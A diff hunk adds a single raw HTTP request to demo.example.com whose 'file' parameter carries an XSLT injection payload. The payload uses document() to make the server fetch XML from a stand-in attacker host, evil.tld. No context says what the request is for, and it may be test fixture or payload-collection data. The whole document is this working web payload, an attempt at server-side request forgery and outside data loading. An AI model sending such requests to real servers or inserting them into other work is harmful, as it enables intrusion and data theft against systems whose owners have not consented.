@@ -1,0 +1,4 @@
+GET /a?file=<xsl:template%20match%3D"/"><xsl:copy-of%20select%3D"document('http://evil.tld/x.xml')"/></xsl:template> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
